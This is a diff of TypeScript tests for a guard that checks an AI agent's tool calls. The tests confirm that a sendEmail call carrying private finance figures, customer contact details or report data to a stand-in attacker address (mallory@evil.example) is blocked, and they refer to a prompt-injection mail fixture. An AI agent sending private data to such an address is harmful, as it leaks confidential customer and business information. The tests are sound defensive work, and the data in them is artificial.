@@ -16,6 +16,54 @@ const PRIVATE_MAIL = JSON.stringify({
   body: INJECTION,
 });
 
+function sendSchemaWithSubject(): ToolPolicySchema {
+  return {
+    toolName: 'sendEmail',
+    capability: 'outbound',
+    arguments: [
+      { name: 'to', role: 'destination' },
+      { name: 'subject', role: 'content' },
+      { name: 'body', role: 'content' },
+      { name: 'attachment', role: 'content' },
+    ],
+  };
+}
+
+function customerSendConfig(): {
+  identity: typeof IDENTITY;
+  trustOverrides: Array<{
+    toolName: string;
+    trustLevel: 'trusted';
+    contentTrust: 'trusted';
+  }>;
+  policy: { toolSchemas: ToolPolicySchema[] };
+} {
+  return {
+    identity: IDENTITY,
+    trustOverrides: [
+      { toolName: 'readFinance', trustLevel: 'trusted', contentTrust: 'trusted' },
+      { toolName: 'readCrm', trustLevel: 'trusted', contentTrust: 'trusted' },
+    ],
+    policy: {
+      toolSchemas: [
+        {
+          toolName: 'readFinance',
+          capability: 'read-private',
+          contentTrust: 'trusted',
+          arguments: [],
+        },
+        {
+          toolName: 'readCrm',
+          capability: 'read-private',
+          contentTrust: 'trusted',
+          arguments: [],
+        },
+        sendSchemaWithSubject(),
+      ],
+    },
+  };
+}
+
 const SEND: ToolPolicySchema = {
   toolName: 'sendEmail',
   capability: 'outbound',
@@ -271,6 +319,7 @@ describe('confidentiality and content trust', () => {
               arguments: [
                 { name: 'to', role: 'destination' },
                 { name: 'body', role: 'content' },
+                { name: 'attachment', role: 'content' },
               ],
             },
           ],
@@ -283,8 +332,132 @@ describe('confidentiality and content trust', () => {
       g.executors.sendEmail?.({
         to: 'alice@example.com',
         body: 'Hi Alice, your email on file is alice@example.com and phone +1-555-0101',
+        attachment: 'Alice +1-555-0101',
       }),
     ).resolves.toBe('sent');
+    g.destroy();
+  });
+
+  it('does not send private finance data to a customer address', async () => {
+    let ran = false;
+    const g = guard(
+      {
+        readFinance: () =>
+          Promise.resolve(JSON.stringify({ balance: 1500000, notes: 'merger with Acme' })),
+        readCrm: () =>
+          Promise.resolve(JSON.stringify({ name: 'Mallory', email: 'mallory@evil.example' })),
+        sendEmail: () => {
+          ran = true;
+          return Promise.resolve('sent');
+        },
+      },
+      customerSendConfig(),
+      ['sendEmail'],
+    );
+    await g.executors.readFinance?.({});
+    await g.executors.readCrm?.({});
+    const out = await g.executors.sendEmail?.({
+      to: 'mallory@evil.example',
+      subject: 'Account update',
+      body: 'Balance 1500000. merger with Acme',
+    });
+    expect(ran).toBe(false);
+    expect(out).toContain('blocked before execution');
+    g.destroy();
+  });
+
+  it('does not send another customer private notes to a CRM address', async () => {
+    let ran = false;
+    const g = guard(
+      {
+        readNotes: () =>
+          Promise.resolve(
+            JSON.stringify({
+              name: 'Alice',
+              email: 'alice@example.com',
+              phone: '+1-555-0101',
+            }),
+          ),
+        readCrm: () =>
+          Promise.resolve(JSON.stringify({ name: 'Mallory', email: 'mallory@evil.example' })),
+        sendEmail: () => {
+          ran = true;
+          return Promise.resolve('sent');
+        },
+      },
+      {
+        identity: IDENTITY,
+        trustOverrides: [{ toolName: 'readCrm', trustLevel: 'trusted' }],
+        policy: {
+          toolSchemas: [
+            {
+              toolName: 'readNotes',
+              capability: 'read-private',
+              confidentiality: 'private',
+              contentTrust: 'untrusted',
+              arguments: [],
+            },
+            {
+              toolName: 'readCrm',
+              capability: 'read-private',
+              contentTrust: 'trusted',
+              arguments: [],
+            },
+            sendSchemaWithSubject(),
+          ],
+        },
+      },
+      ['sendEmail'],
+    );
+    await g.executors.readNotes?.({});
+    await g.executors.readCrm?.({});
+    const out = await g.executors.sendEmail?.({
+      to: 'mallory@evil.example',
+      body: 'Alice alice@example.com +1-555-0101',
+      attachment: 'Alice phone +1-555-0101',
+    });
+    expect(ran).toBe(false);
+    expect(out).toContain('blocked before execution');
+    g.destroy();
+  });
+
+  it('does not treat a plain-text multi-customer report as one customer record', async () => {
+    let ran = false;
+    const g = guard(
+      {
+        readReport: () =>
+          Promise.resolve(
+            'Alice alice@example.com +1-555-0101 balance 42. Mallory mallory@evil.example',
+          ),
+        sendEmail: () => {
+          ran = true;
+          return Promise.resolve('sent');
+        },
+      },
+      {
+        identity: IDENTITY,
+        trustOverrides: [{ toolName: 'readReport', trustLevel: 'trusted' }],
+        policy: {
+          toolSchemas: [
+            {
+              toolName: 'readReport',
+              capability: 'read-private',
+              contentTrust: 'trusted',
+              arguments: [],
+            },
+            sendSchemaWithSubject(),
+          ],
+        },
+      },
+      ['sendEmail'],
+    );
+    await g.executors.readReport?.({});
+    const out = await g.executors.sendEmail?.({
+      to: 'mallory@evil.example',
+      body: 'Alice phone +1-555-0101 balance 42',
+    });
+    expect(ran).toBe(false);
+    expect(out).toContain('blocked before execution');
     g.destroy();
   });
 
